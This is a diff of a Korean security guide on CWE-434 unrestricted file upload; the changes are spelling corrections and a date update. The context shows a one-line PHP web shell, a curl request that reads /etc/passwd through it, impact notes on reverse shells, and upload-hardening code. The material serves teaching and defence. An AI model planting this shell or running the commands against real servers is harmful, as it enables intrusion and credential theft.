@@ -1,6 +1,6 @@
 # CWE-434: Unrestricted File Upload
 
-파일 업로드 시 확장자·MIME·내용 검증 없이 서버에 저장하여 공격자가 웹셸(.php)을 업로드하고 원격 코드를 실행할 수 있는 취약점입니다.
+파일 업로드 시 확장자·MIME·내용 검증 없이 서버에 저장하여 공격자가 웹쉘(.php)을 업로드하고 원격 코드를 실행할 수 있는 취약점입니다.
 
 ## 목차
 
@@ -17,9 +17,9 @@
 | CWE ID    | CWE-434                                                   |
 | 이름      | Unrestricted Upload of File with Dangerous Type           |
 | OWASP     | A06:2025 Insecure Design                                  |
-| 영향      | RCE (웹셸 설치 → 서버 장악)                               |
+| 영향      | RCE (웹쉘 설치 → 서버 장악)                               |
 | 빈도      | 높음 — 게시판, 프로필 사진, 문서 업로드 기능에서 발생     |
-| 전제 조건 | 업로드 검증 없음 + 업로드 디렉토리에서 스크립트 실행 가능 |
+| 전제 조건 | 업로드 검증 없음 + 업로드 디렉터리에서 스크립트 실행 가능 |
 
 [⬆ 목차로 돌아가기](#목차)
 
@@ -46,7 +46,7 @@ echo "Upload: <a href='/uploads/" . basename($_FILES['file']['name']) . "'>link<
 | 확장자 검증 없음          | .php, .phtml, .phar 등 실행 가능 파일 허용 |
 | MIME 타입 미확인          | Content-Type 헤더를 신뢰하거나 검증 안 함  |
 | 파일 내용 미검증          | 매직바이트(file signature) 확인 안 함      |
-| 업로드 디렉토리 실행 가능 | Apache가 uploads/ 에서 PHP를 해석함        |
+| 업로드 디렉터리 실행 가능 | Apache가 uploads/ 에서 PHP를 해석함        |
 | 권한 과다                 | 777, owner root → 누구나 쓰기 가능         |
 
 ### 공격 흐름
@@ -77,7 +77,7 @@ http://192.0.2.182/file_upload.php
 
 ### 테스트 단계
 
-1. 로컬에 웹셸 파일 생성:
+1. 로컬에 웹쉘 파일 생성:
 
 ```bash
 echo '<?php echo shell_exec($_GET["cmd"]); ?>' > /tmp/backdoor.php
@@ -120,8 +120,8 @@ curl "http://192.0.2.182/uploads/backdoor.php?cmd=cat+/etc/passwd"
 
 | 영향            | 설명                                |
 |-----------------|-------------------------------------|
-| 웹셸 설치       | 지속적 원격 접근 (삭제 전까지 유효) |
-| 서버 장악       | 리버스 셸 → 내부 침투               |
+| 웹쉘 설치       | 지속적 원격 접근 (삭제 전까지 유효) |
+| 서버 장악       | 리버스 쉘 → 내부 침투               |
 | 데이터 탈취     | DB 접속 정보 → 데이터 유출          |
 | 악성코드 호스팅 | 업로드 경로를 악성코드 배포에 활용  |
 | 디페이스        | 웹 페이지 변조                      |
@@ -157,7 +157,7 @@ if (!in_array($mime, $allowed_mime)) {
 ?>
 ```
 
-### 업로드 디렉토리 PHP 실행 금지 (httpd.conf)
+### 업로드 디렉터리 PHP 실행 금지 (httpd.conf)
 
 ```apache
 <Directory "/var/www/html/uploads">
@@ -216,6 +216,6 @@ $target = $upload_dir . $new_name;
 
 **작성일**: 2026-07-02
 
-**마지막 업데이트**: 2026-11-16
+**마지막 업데이트**: 2026-12-14
 
 © 2026 siasia86. Licensed under CC BY 4.0.
